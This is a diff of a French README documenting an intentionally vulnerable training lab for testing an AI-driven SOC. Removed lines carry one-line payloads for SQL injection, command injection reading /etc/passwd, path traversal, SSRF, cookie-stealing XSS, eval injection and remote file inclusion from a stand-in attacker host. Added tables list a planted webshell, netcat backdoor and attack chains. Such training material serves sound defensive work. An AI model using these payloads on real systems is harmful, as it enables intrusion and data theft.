@@ -2,428 +2,144 @@
 
 ⚠️ **ATTENTION**: Cette application contient des vulnérabilités INTENTIONNELLES à des fins de formation et de test SOC. **NE JAMAIS DÉPLOYER EN PRODUCTION**.
 
-## Liste des Vulnérabilités Implémentées
-
-### 15. **DistCC RCE** (CVE-2004-2687)
-- **Localisation**: Port 3632 ouvert sur le conteneur
-- **Impact**: Exécution de code à distance (RCE) sans authentification
-- **Exploitation**: Utilisation du protocole DistCC pour exécuter des commandes shell arbitraires sur le serveur de compilation.
-
-### 16. **Redis Non Protégé** (CWE-306)
-- **Localisation**: Port 6379 sans mot de passe
-- **Impact**: Accès complet à la base de données, possibilité d'écriture de fichiers (SSH keys/Cron)
-- **Exploitation**: Connexion directe via client Redis ou Telnet, commande `CONFIG SET` pour écrire des fichiers ou `FLUSHALL`.
-
-### 17. **Samba SMBv1** (CVE-2017-0144 / EternalBlue)
-- **Localisation**: Port 445 avec protocole NT1 (SMBv1) activé
-- **Impact**: RCE critique (WannaCry vector), DoS
-- **Exploitation**: Exploits de corruption de mémoire SMBv1 buffer overflow.
-
-### 18. **SNMP Public Community** (CWE-160)
-- **Localisation**: Port 161/UDP, communauté 'public'
-- **Impact**: Divulgation d'informations système (OS, processus, interfaces)
-- **Exploitation**: `snmpwalk -v 2c -c public target_ip` pour énumérer la configuration système.
-
-### 19. **Telnet (Texte Clair)** (CWE-319)
-- **Localisation**: Port 23
-- **Impact**: Sniffing d'identifiants, pas de chiffrement
-- **Exploitation**: Interception de trafic réseau (Wireshark) pour voler les logins.
-
-### 20. **Heartbleed** (CVE-2014-0160)
-- **Localisation**: OpenSSL 1.0.1f compilé manuellement
-- **Impact**: Fuite de mémoire serveur (clés privées, sessions)
-- **Exploitation**: Envoi de requête Heartbeat malformée pour lire 64KB de mémoire vive.
-
-### 21. **Shellshock** (CVE-2014-6271)
-- **Localisation**: Variable d'environnement injectée et bash vulnérable
-- **Impact**: Exécution de commandes via variables d'environnement
-- **Exploitation**: Injection de `() { :;}; echo vulnerable` dans les en-têtes HTTP ou variables SSH.
-
-### 1. **Clé Secrète Faible** (CWE-798)
-- **Localisation**: `app.secret_key = 'super_secret_key_123'`
-- **Impact**: Prédiction de sessions, usurpation d'identité
-- **Exploitation**: Déchiffrer les cookies de session Flask
-
-### 2. **Mode Debug Activé en Production** (CWE-489)
-- **Localisation**: `app.config['DEBUG'] = True`
-- **Impact**: Divulgation d'informations sensibles, exécution de code
-- **Exploitation**: Accès au débogueur interactif Werkzeug
-
-### 3. **Injection SQL** (CWE-89)
-- **Localisation**: Route `/login` - Concaténation directe de strings
-- **Impact**: Lecture/modification de base de données, bypass d'authentification
-- **Exploitation**: 
-  ```
-  username: admin' OR '1'='1' --
-  password: n'importe quoi
-  ```
-
-### 4. **Divulgation d'Informations Sensibles** (CWE-209)
-- **Localisation**: Messages d'erreur détaillés dans `/login`
-- **Impact**: Révélation de la structure de la base de données
-- **Exploitation**: Erreurs SQL affichent les requêtes complètes
-
-### 5. **Politique de Mot de Passe Faible** (CWE-521)
-- **Localisation**: Route `/register` - Aucune validation
-- **Impact**: Comptes facilement compromissables
-- **Exploitation**: Créer un compte avec mot de passe "1"
-
-### 6. **Stockage de Mots de Passe en Clair** (CWE-256)
-- **Localisation**: Base de données - Passwords non hachés
-- **Impact**: Compromission totale en cas de fuite
-- **Exploitation**: Accès direct à la DB pour voir tous les mots de passe
-
-### 7. **Path Traversal** (CWE-22)
-- **Localisation**: Route `/upload` - Paramètre `custom_filename`
-- **Impact**: Écriture de fichiers n'importe où sur le système
-- **Exploitation**: 
-  ```
-  custom_filename: ../../../etc/malicious.txt
-  ```
-
-### 8. **Upload de Fichiers Non Restreint** (CWE-434)
-- **Localisation**: Aucune validation du type de fichier
-- **Impact**: Upload de webshells, fichiers malveillants
-- **Exploitation**: Uploader un fichier .php, .sh, .exe
-
-### 9. **Insecure Direct Object Reference (IDOR)** (CWE-639)
-- **Localisation**: Route `/file/<file_id>`
-- **Impact**: Accès à des fichiers d'autres utilisateurs
-- **Exploitation**: 
-  ```
-  GET /file/1
-  GET /file/2  (fichiers d'autres utilisateurs)
-  ```
-
-### 10. **Injection de Commandes** (CWE-78)
-- **Localisation**: Route `/ping`
-- **Impact**: Exécution de commandes système arbitraires
-- **Exploitation**:
-  ```
-  /ping?host=localhost; cat /etc/passwd
-  /ping?host=localhost && whoami
-  ```
-
-### 11. **Server-Side Request Forgery (SSRF)** (CWE-918)
-- **Localisation**: Route `/fetch`
-- **Impact**: Accès au réseau interne, scan de ports
-- **Exploitation**:
-  ```
-  /fetch?url=http://localhost:8000/debug/users
-  /fetch?url=file:///etc/passwd
-  ```
-
-### 12. **Cross-Site Scripting (XSS)** (CWE-79)
-- **Localisation**: Route `/search` - Reflected XSS
-- **Impact**: Vol de cookies, redirection malveillante
-- **Exploitation**:
-  ```
-  /search?q=<script>alert(document.cookie)</script>
-  ```
-
-### 13. **Endpoint de Debug Exposé** (CWE-215)
-- **Localisation**: Route `/debug/users`
-- **Impact**: Divulgation de tous les utilisateurs et mots de passe
-- **Exploitation**: `GET /debug/users` (aucune auth requise)
-
-### 14. **Contrôle d'Accès Manquant** (CWE-862)
-- **Localisation**: Route `/admin`
-- **Impact**: Accès aux fonctions admin sans privilèges
-- **Exploitation**: N'importe quel utilisateur connecté peut accéder
-
-### 15. **Mass Assignment / Privilege Escalation** (CWE-915)
-- **Localisation**: Route `/profile/update`
-- **Impact**: Élévation de privilèges, modification du rôle
-- **Exploitation**:
-  ```json
-  POST /profile/update
-  {"role": "admin", "api_key": "new_key"}
-  ```
-
-### 16. **Exposition du Service** (CWE-200)
-- **Localisation**: `app.run(debug=True, host='0.0.0.0')`
-- **Impact**: Application accessible depuis l'extérieur en mode debug
-- **Exploitation**: Accès au debugger depuis n'importe quelle IP
-
-### 17. **Désérialisation Non Sécurisée (Pickle)** (CWE-502)
-- **Localisation**: Route `/deserialize`
-- **Impact**: Exécution de code à distance (RCE)
-- **Exploitation**: Envoyer un objet Python malveillant sérialisé
-
-### 18. **XXE Injection** (CWE-611)
-- **Localisation**: Route `/parse_xml`
-- **Impact**: Divulgation de fichiers locaux, SSRF
-- **Exploitation**: Envoyer un XML avec des entités externes définies
-
-### 19. **Command Injection (Subprocess)** (CWE-78)
-- **Localisation**: Route `/execute`
-- **Impact**: RCE immédiat
-- **Exploitation**: `command=id`
-
-### 20. **IDOR Profil Utilisateur** (CWE-639)
-- **Localisation**: Route `/api/user/<id>/profile`
-- **Impact**: Fuite de données personnelles
-- **Exploitation**: Itérer sur les ID utilisateurs
-
-### 21. **Injection SQL Arbitraire** (CWE-89)
-- **Localisation**: Route `/db/query`
-- **Impact**: Contrôle total de la DB
-- **Exploitation**: Envoyer une requête SQL brute en JSON
-
-### 22. **Gestion de Session Faible** (CWE-384)
-- **Localisation**: Route `/api/session/hijack`
-- **Impact**: Vol de session
-- **Exploitation**: Tokens prédictibles générés par `random`
-
-### 23. **Upload et Exécution** (CWE-434)
-- **Localisation**: Route `/upload/exec`
-- **Impact**: RCE
-- **Exploitation**: Upload de script + exécution directe
-
-### 24. **Logs Sensibles** (CWE-532)
-- **Localisation**: Route `/api/log/sensitive`
-- **Impact**: Fuite de secrets dans les logs
-- **Exploitation**: Lire `/tmp/app_debug.log`
-
-### 25. **SSRF Proxy** (CWE-918)
-- **Localisation**: Route `/proxy`
-- **Impact**: Scan réseau interne
-- **Exploitation**: `?url=http://localhost:22`
-
-### 26. **Remote File Inclusion (RFI)** (CWE-98)
-- **Localisation**: Route `/include`
-- **Impact**: Exécution de code remote ou lecture de fichier
-- **Exploitation**: `?file=http://attaquant.com/mal.py`
-
-### 27. **Désérialisation JSON** (CWE-502)
-- **Localisation**: Route `/deserialize/json`
-- **Impact**: RCE potentiel selon le parser
-- **Exploitation**: Payloads JSON malveillants
-
-### 28. **Mots de passe Faibles Autorisés** (CWE-521)
-- **Localisation**: Route `/register/weak`
-- **Impact**: Bruteforce facile
-- **Exploitation**: Enregistrer un admin avec mdp "1"
-
-### 29. **Bypass Authentification** (CWE-287)
-- **Localisation**: Route `/auth/bypass`
-- **Impact**: Connexion sans mot de passe
-- **Exploitation**: `username=admin' --`
-
-### 30. **Open Redirect** (CWE-601)
-- **Localisation**: Route `/redir/open`
-- **Impact**: Phishing
-- **Exploitation**: `?next=http://evil.com`
-
-### 31. **Privilege Escalation** (CWE-269)
-- **Localisation**: Route `/admin/grant`
-- **Impact**: Devenir admin sans droit
-- **Exploitation**: `user=moi`
-
-### 32. **Timing Attack** (CWE-208)
-- **Localisation**: Route `/timing/check`
-- **Impact**: Découverte de secrets
-- **Exploitation**: Mesurer le temps de réponse pour deviner le PIN
-
-### 33. **Crypto Faible (DES)** (CWE-327)
-- **Localisation**: Route `/crypto/weak`
-- **Impact**: Déchiffrement facile
-- **Exploitation**: Craquer la clé 8 bytes
-
-### 34. **Verbose Error Messages** (CWE-209)
-- **Localisation**: Route `/error/verbose`
-- **Impact**: Fuite de stacktrace
-- **Exploitation**: Provoquer une erreur (div par zero)
-
-### 35. **Eval Injection** (CWE-95)
-- **Localisation**: Route `/calc`
-- **Impact**: RCE
-- **Exploitation**: `expr=__import__('os').system('id')`
-
-### 36. **Exec Injection** (CWE-95)
-- **Localisation**: Route `/serialize/exec`
-- **Impact**: RCE
-- **Exploitation**: Code python arbitraire
-
-### 37. **Mass Assignment** (CWE-915)
-- **Localisation**: Route `/profile/update/mass`
-- **Impact**: Modification de champs protégés
-- **Exploitation**: Modifier `role` ou `credits`
-
-### 38. **SQL Injection (Search)** (CWE-89)
-- **Localisation**: Route `/search/inject`
-- **Impact**: Dump de la base
-- **Exploitation**: `?q=' OR '1'='1`
-
-### 39. **Auth en Clair** (CWE-319)
-- **Localisation**: Route `/api/auth/insecure`
-- **Impact**: Interception d'identifiants
-- **Exploitation**: Sniffing réseau
-
-### 40. **Validation Client-Side Uniquement** (CWE-602)
-- **Localisation**: Route `/validate/client`
-- **Impact**: Bypass de sécurité
-- **Exploitation**: Envoyer des données brutes sans passer par le JS
-
-### 41. **Admin sans Auth** (CWE-284)
-- **Localisation**: Route `/api/admin/settings`
-- **Impact**: Modification de config
-- **Exploitation**: Accès direct
-
-### 42. **File Download Traversal** (CWE-22)
-- **Localisation**: Route `/file/download/any`
-- **Impact**: Lecture de fichiers système
-- **Exploitation**: `?path=../../../../etc/passwd`
-
-### 43. **Mode ECB (Crypto)** (CWE-327)
-- **Localisation**: Route `/cipher/mode`
-- **Impact**: Patterns visibles dans le chiffré
-- **Exploitation**: Analyse cryptographique visuelle
-
-### 44. **Action Critique Non Loggée** (CWE-778)
-- **Localisation**: Route `/action/unlogged`
-- **Impact**: Non-répudiation impossible
-- **Exploitation**: Actions invisibles pour le SOC
-
-### 45. **IDOR Contenu Fichier** (CWE-639)
-- **Localisation**: Route `/file/<id>/content`
-- **Impact**: Lecture de fichiers privés
-- **Exploitation**: Enumeration d'ID
-
-### 46. **JSON Injection** (CWE-74)
-- **Localisation**: Route `/api/json/concat`
-- **Impact**: Modification de structure JSON
-- **Exploitation**: `?name=", "role": "admin"`
-
-### 47. **Unsafe URL Params** (CWE-20)
-- **Localisation**: Route `/navigate/param`
-- **Impact**: Redirection / Injection
-- **Exploitation**: Caractères spéciaux non encodés
-
-### 48. **Missing CSP** (CWE-1021)
-- **Localisation**: Route `/page/no-csp`
-- **Impact**: XSS facilité
-- **Exploitation**: Injection de scripts externes
-
-### 49. **Race Condition (Crédits)** (CWE-362)
-- **Localisation**: Route `/credit/add`
-- **Impact**: Duplication d'argent
-- **Exploitation**: Requêtes parallèles rapides
-
-### 50. **Null Byte Injection** (CWE-626)
-- **Localisation**: Route `/file/read`
-- **Impact**: Bypass filtre d'extension
-- **Exploitation**: `?name=secret.py%00.txt`
-
-### 51. **MD5 Hashing** (CWE-327)
-- **Localisation**: Route `/crypto/md5`
-- **Impact**: Collisions, crack rapide
-- **Exploitation**: Rainbow tables
-
-### 52. **Missing HTTPS** (CWE-319)
-- **Localisation**: Route `/api/sensitive`
-- **Impact**: Interception
-- **Exploitation**: Man-in-the-Middle
-
-### 53. **Unsafe Reflection** (CWE-470)
-- **Localisation**: Route `/reflect/call`
-- **Impact**: Exécution de code
-- **Exploitation**: Appeler `os.system`
-
-### 54. **Integer Overflow** (CWE-190)
-- **Localisation**: Route `/calc/math`
-- **Impact**: Erreurs logiques, crash
-- **Exploitation**: Grands nombres négatifs
-
-### 55. **Session Fixation** (CWE-384)
-- **Localisation**: Route `/session/fixed`
-- **Impact**: Vol de compte
-- **Exploitation**: Définir le SID de la victime
-
-### 56-65. **Vulnérabilités Ciblées DAST (ZAP)**
-- **Headers Manquants**: Pas de HSTS, X-Frame, CSP (V56)
-- **CORS Permissif**: `Access-Control-Allow-Origin: *` (V57)
-- **Cookies Insecure**: Pas de Secure/HttpOnly (V58)
-- **HTML Comments**: Fuite de secrets dans le code source (V59)
-- **Stored XSS**: Dans le guestbook (V60)
-- **Cache Poisoning**: Sur données sensibles (V61)
-- **Basic Auth HTTP**: Sans chiffrement (V62)
-- **Backup File**: `/app.py.bak` accessible (V63)
-- **SQLi Header**: Injection via User-Agent (V64)
-- **Reflected XSS**: Via URL Path (V65)
-
-### 78-80. **Vulnérabilités Avancées & Infrastructure**
-- **Unrestricted Upload**: Bypass MIME types (V78)
-- **Clickjacking**: Endpoint dédié sans protection frame (V79)
-- **HTTP Parameter Pollution**: Paramètres dupliqués (V80)
-
-## Scénarios de Test pour IA SOC
-
-### Scénario 1: Détection d'Injection SQL
-1. Tentatives multiples de login avec payloads SQL
-2. Patterns suspects dans les logs: `'OR'`, `--`, `UNION SELECT`
-3. Priorité: **CRITIQUE**
-
-### Scénario 2: Scan de Vulnérabilités
-1. Détection de scans nmap/nikto
-2. Requêtes vers endpoints inhabituels (/debug/*, /admin)
-3. Priorité: **MOYENNE**
-
-### Scénario 3: Exploitation SSRF
-1. Requêtes vers IPs internes (192.168.x.x, 127.0.0.1)
-2. Accès à des services non publics
-3. Priorité: **HAUTE**
-
-### Scénario 4: Upload de Fichiers Malveillants
-1. Upload de fichiers .sh, .php avec contenu suspect
-2. Tentatives de path traversal (../)
-3. Priorité: **HAUTE**
-
-### Scénario 5: Tentatives d'Élévation de Privilèges
-1. Requêtes POST vers /profile/update avec "role": "admin"
-2. Accès non autorisé à /admin
-3. Priorité: **CRITIQUE**
-
-## Utilisation pour Tests SOC
-
-```bash
-# 1. Lancer l'architecture
-cd Conteneur_Architecture
-docker compose up --build
-
-# 2. Se connecter à un PC client
-docker exec -it pc1 bash
-
-# 3. Tester les vulnérabilités
-# SQL Injection
-curl -X POST http://getmynote-server:8000/login \
-  -d "username=admin' OR '1'='1' --&password=test"
-
-# Command Injection
-curl "http://getmynote-server:8000/ping?host=localhost;whoami"
-
-# XSS
-curl "http://getmynote-server:8000/search?q=<script>alert('XSS')</script>"
-
-# SSRF
-curl "http://getmynote-server:8000/fetch?url=http://localhost:8000/debug/users"
-
-# 4. L'IA SOC devrait détecter et prioriser ces attaques
-```
-
-## Métriques de Priorisation pour l'IA
-
-| Vulnérabilité | Sévérité CVSS | Impact | Priorité SOC |
-|---------------|---------------|---------|--------------|
-| SQL Injection | 9.8 | Critique | P1 |
-| Command Injection | 9.8 | Critique | P1 |
-| Privilege Escalation | 8.8 | Haute | P1 |
-| SSRF | 8.6 | Haute | P2 |
-| XSS | 7.2 | Moyenne | P2 |
-| IDOR | 7.5 | Haute | P2 |
-| Upload Non Restreint | 8.1 | Haute | P2 |
-| Info Disclosure | 5.3 | Moyenne | P3 |
+Ce document recense toutes les failles implémentées dans l'application Flask (`app.py`) et l'infrastructure Docker (`Dockerfile`).
+
+## 1. Vulnérabilités d'Infrastructure (Docker / Système)
+
+Ces vulnérabilités sont présentes au niveau du système d'exploitation du conteneur `getmynote-server`. (Total: 21)
+
+| ID | Vulnérabilité (CVE/CWE) | Port/Service | Description |
+|----|-------------------------|--------------|-------------|
+| **INF-01** | **DistCC RCE** (CVE-2004-2687) | 3632/TCP | Exécution de commandes arbitraires via le démon de compilation distribuée. |
+| **INF-02** | **Tomcat Ghostcat** (CVE-2020-1938) | 8009/TCP | Lecture de fichiers arbitraires et RCE via protocole AJP. |
+| **INF-03** | **Redis Unprotected** (CWE-306) | 6379/TCP | Base de données NoSQL exposée sans authentification (Bind 0.0.0.0). |
+| **INF-04** | **Samba SMBv1** (CVE-2017-0144) | 445/TCP | Configuration vulnérable à EternalBlue + Partage inscriptible (SambaCry). |
+| **INF-05** | **VSFTPD Backdoor** (CVE-2011-2523) | 6200/TCP | Backdoor Python simulant la faille : accès root sur port 6200. |
+| **INF-06** | **Shellshock** (CVE-2014-6271) | HTTP Headers | Bash obsolète vulnérable aux injections via variables d'environnement. |
+| **INF-07** | **Struts2 S2-045** (CVE-2017-5638) | 8080/TCP | RCE via Header `Content-Type` sur l'app Tomcat. |
+| **INF-08** | **WebLogic T3 RCE** (Simulé) | 7001/TCP | Simulation de service vulnérable à la désérialisation Java. |
+| **INF-09** | **Elasticsearch RCE** (CVE-2014-3120) | 9200/TCP | Simulation de l'exécution de script Groovy sandbox bypass. |
+| **INF-10** | **Telnet Cleartext** (CWE-319) | 23/TCP | Service Telnet non chiffré exposé via Xinetd. |
+| **INF-11** | **Heartbleed** (CVE-2014-0160) | N/A | OpenSSL 1.0.1f compilé manuellement vulnérable au vol de mémoire. |
+| **INF-12** | **SSH Root Login** (CVE-2018-15473) | 22/TCP | SSH autorise root + mots de passe vides + énumération utilisateurs. |
+| **INF-13** | **TFTP Writable** (CVE-2018-1111) | 69/UDP | TFTP permet l'upload de fichiers arbitraires sans auth. |
+| **INF-14** | **NFS No Root Squash** (Misconfig) | 2049/TCP | Partage NFS montable avec droits root complets sur le serveur. |
+| **INF-15** | **Sudo NOPASSWD** (CVE-2021-3156) | Ligne de com. | Utilisateurs `user` et `admin` peuvent passer root sans mot de passe. |
+| **INF-16** | **Insecure Permissions** (PrivEsc) | FS Local | `/etc/passwd`, `/etc/shadow` en 777 (modifiables par tous). |
+| **INF-17** | **Weak Passwords** (CWE-521) | Auth | Comptes `admin:admin123` et `user:user` présents. |
+| **INF-18** | **SNMP Public** (CVE-1999-0517) | 161/UDP | Communauté SNMP `public` par défaut (info disclosure). |
+| **INF-19** | **Anonymous FTP** (CWE-284) | 21/TCP | VSFTPD autorise upload et création de dossier en anonyme. |
+| **INF-20** | **Netcat Backdoor** (Misconfig) | Ligne de com. | Binaire `nc` avec option `-e` disponible (reverse shell facile). |
+| **INF-21** | **PHP Webshell** (Backdoor) | 80/TCP | Webshell `/shell.php` pré-installé sur le serveur Web. |
 
 ---
-**Date de création**: Janvier 2026  
-**Contexte**: Projet M2 - SOC IA
+
+## 2. Vulnérabilités Applicatives (Web / app.py)
+
+Code source : `FileTransferLike/app.py`
+
+### Fondamentales (1-18)
+| ID | Nom | Endpoint | Description |
+|----|-----|----------|-------------|
+| **V01** | Weak Secret Key | `Global` | Clé secrète `super_secret_key_123` hardcodée prédictible. |
+| **V02** | Debug Mode | `Global` | `app.config['DEBUG'] = True` activé en production. |
+| **V03** | SQL Injection | `/login` | Concaténation directe de chaînes dans la requête SQL login. |
+| **V04** | Info Disclosure | `/login` | Messages d'erreurs SQL détaillés retournés au client. |
+| **V05** | Weak Passwords | `/register` | Aucune politique de complexité de mot de passe. |
+| **V06** | Cleartext Passwords | `Database` | Stockage des mots de passe en clair (pas de hash). |
+| **V07** | Path Traversal | `/upload` | Paramètre `custom_filename` permet d'écrire hors du dossier upload. |
+| **V08** | Unrestricted Upload | `/upload` | Pas de validation de type de fichier (webshells possibles). |
+| **V09** | IDOR (Files) | `/file/<id>` | Accès aux fichiers d'autres utilisateurs sans vérification. |
+| **V10** | Command Injection | `/ping` | Paramètre `host` passé directement au shell système. |
+| **V11** | SSRF | `/fetch` | Paramètre `url` permet de scanner le réseau interne/localhost. |
+| **V12** | Reflected XSS | `/search` | Paramètre `q` réinjecté dans le HTML sans échappement. |
+| **V13** | Debug Endpoint | `/debug/users`| Route cachée exposant toute la base utilisateurs (JSON). |
+| **V14** | Broken Access Control | `/admin` | Panneau admin accessible par simple URL sans rôle admin. |
+| **V15** | Mass Assignment | `/profile/update`| Modification possible du champ `role` via JSON. |
+| **V16** | Exposed Interface | `Main` | Bind sur `0.0.0.0` exposant le service au réseau externe. |
+| **V17** | Insecure Deserialization | `/deserialize` | Utilisation de `pickle.load()` sur entrée utilisateur (RCE). |
+| **V18** | XXE Injection | `/parse_xml` | Parser XML configuré pour résoudre les entités externes. |
+
+### Failles Logiques & Avancées (19-30)
+| ID | Nom | Endpoint | Description |
+|----|-----|----------|-------------|
+| **V19** | Open Redirect | `/redirect` | Redirection vers URL arbitraire sans validation. |
+| **V20** | Race Condition | `/download/<id>` | Time-of-check Time-of-use (TOCTOU) sur téléchargement. |
+| **V21** | Insecure Randomness | `/generate_token` | Utilisation de `random` (non-crypto) pour tokens sécurité. |
+| **V22** | Hardcoded Credentials | `/api/config` | API Key et AWS Secret hardcodés et exposés en JSON. |
+| **V23** | Arbitrary File Read | `/download_any` | Lecture de n'importe quel fichier système (`/etc/passwd`). |
+| **V24** | NoSQL/SQL Injection | `/filter` | Injection dans clause WHERE via JSON non assaini. |
+| **V25** | CRLF Injection | `/goto` | Injection de headers HTTP via paramètre `target` (Split Response). |
+| **V26** | Broken Crypto | `/encrypt` | Utilisation d'un IV hardcodé et statique pour AES. |
+| **V27** | Unsafe Reflection | `/library/<lib>` | Import dynamique de modules Python arbitraires. |
+| **V28** | Integer Overflow | `/transfer` | Transfert de montants négatifs pour créditer un compte. |
+| **V29** | Missing CSRF | `/delete_account` | Suppression de compte par simple requête POST sans token. |
+| **V30** | Excessive Data Exposure | `/api/all_files` | Dump complet des métadonnées fichiers sans auth. |
+
+### Extension Phase 2 (31-55)
+| ID | Nom | Endpoint | Description |
+|----|-----|----------|-------------|
+| **V31** | Command Injection (subprocess) | `/execute` | Injection via `subprocess.run` sans shell=True mais args unsafe. |
+| **V32** | IDOR (Profile) | `/api/user/<id>/profile` | Lecture profil autre utilisateur par ID numérique. |
+| **V33** | Arbitrary DB Query | `/db/query` | Exécution de SQL brut passé en JSON. |
+| **V34** | Session Hijacking | `/api/session/hijack` | Génération de Session ID prédictible. |
+| **V35** | Upload Executable | `/upload/exec` | Upload spécifique autorisant `.exe`/`.sh` et exécution immédiate. |
+| **V36** | Sensitive Logging | `/api/log/sensitive` | Écriture de secrets dans `/tmp/app_debug.log` lisible. |
+| **V37** | SSRF (Proxy) | `/proxy` | Proxy ouvert permettant d'attaquer l'intranet. |
+| **V38** | RFI (Remote File Incl.) | `/include` | Inclusion de code python distant via URL. |
+| **V39** | JSON Deserialization | `/deserialize/json` | Désérialisation unsafe d'objets JSON complexes. |
+| **V40** | Weak Registration | `/register/weak` | Autorise password="1" pour admin. |
+| **V41** | Auth Bypass | `/auth/bypass` | Login possible par manipulation de paramètres booléens. |
+| **V42** | Open Redirect (Alt) | `/redir/open` | Variante open redirect sur endpoint différent. |
+| **V43** | Privilege Escalation | `/admin/grant` | Endpoint permettant de se self-grant admin. |
+| **V44** | Timing Attack | `/timing/check` | Vérification de PIN vulnérable aux attaques temporelles. |
+| **V45** | Weak Crypto (Algo) | `/crypto/weak` | Utilisation d'algorithmes obsolètes (DES/RC4). |
+| **V46** | Verbose Errors | `/error/verbose` | Stacktrace complète exposée publiquement. |
+| **V47** | Eval Injection | `/calc` | Utilisation de `eval()` python sur input utilisateur. |
+| **V48** | Exec Injection | `/serialize/exec` | Utilisation de `exec()` sur payload sérialisé. |
+| **V49** | Mass Assignment (Alt) | `/profile/update/mass` | Variante sur champs critiques (crédits, id). |
+| **V50** | Search SQL Injection | `/search/inject` | Variante SQLi sur champ recherche. |
+| **V51** | Insecure Auth | `/api/auth/insecure` | Authentification basique transmettant creds sans protection. |
+| **V52** | Client-Side Validation | `/validate/client` | Sécurité reposant uniquement sur JS (bypassable). |
+| **V53** | Missing ACL | `/api/admin/settings` | Settings admin sans contrôle de liste d'accès. |
+| **V54** | Download Traversal | `/file/download/any` | Variante traversal pour téléchargement. |
+| **V55** | Weak Cipher Mode | `/cipher/mode` | Utilisation mode ECB (Electronic Code Book). |
+
+### Ciblées pour Scanner DAST / ZAP (56-68)
+| ID | Nom | Endpoint | Description |
+|----|-----|----------|-------------|
+| **V56** | Missing Security Headers | `Global` | Absence de HSTS, X-Frame-Options, CSP, X-Content-Type-Options. |
+| **V57** | Insecure CORS | `/api/cors/data` | Header `Access-Control-Allow-Origin: *`. |
+| **V58** | Insecure Cookies | `/set_insecure_cookie` | Cookies sans flags `Secure` ou `HttpOnly`. |
+| **V59** | Comments Leakage | `/comments` | Commentaires HTML contenant des secrets/TODOs. |
+| **V60** | Stored XSS | `/guestbook` | XSS persistant stocké en base et réaffiché. |
+| **V61** | Cache Poisoning | `/api/sensitive/cached` | Headers de cache mal configurés sur données privées. |
+| **V62** | Basic Auth HTTP | `/basic_auth` | Auth Basic sur port 80 (reniflage trivial). |
+| **V63** | Source Code Disclosure | `/app.py.bak` | Fichier de sauvegarde du code source accessible. |
+| **V64** | User-Agent SQLi | `/log/ua` | Injection SQL via le header HTTP `User-Agent`. |
+| **V65** | URL Path XSS | `/welcome/<name>` | XSS reflété via le chemin de l'URL (URL encoding bypass). |
+| **V66** | Unrestricted Upload | `/avatar/upload` | Upload sans vérification MIME (variante). |
+| **V67** | Clickjacking | `/iframe/widget` | Page sensible intégrable dans une iframe. |
+| **V68** | HTTP Parameter Pollution | `/social/feed` | Comportement indéfini lors de paramètres dupliqués. |
+
+---
+
+## Scénarios d'Attaque Recommandés
+
+### 1. Scénario "Full Compromise"
+1. **Reconnaissance**: Scanner les ports (Nmap) -> Découverte Tomcat (8009) ou Web (8000).
+2. **Intrusion**: Utiliser Shellshock (Port 80) ou Tomcat Ghostcat pour RCE initial.
+3. **Persistance**: Créer un user backdoor via l'application Web (`/register`).
+4. **Pivot**: Utiliser le SSRF (`/fetch`) pour scanner le localhost et trouver le port Redis (6379).
+5. **Exfiltration**: Dumper la base de données via SQL Injection (`/login`).
+
+### 2. Scénario "Web Application" (OWASP Top 10)
+1. **Injection**: SQLi sur `/login`.
+2. **Auth**: Bruteforce sur `/login` ou création compte faible.
+3. **XSS**: Vol de session admin via `/search` (Reflected) ou `/guestbook` (Stored).
+4. **Désérialisation**: RCE via upload pickle sur `/deserialize`.
+5. **Composants**: Exploitation Struts2 ou bibliothèque Python vulnérable.
+
+### 3. Scénario "Réseau Interne"
+1. **Accès initial**: Via SMB (EternalBlue simulé) ou FTP Backdoor (port 6200).
+2. **Mouvement Latéral**: Utilisation de `distcc` pour compiler/exécuter du code sur les voisins.
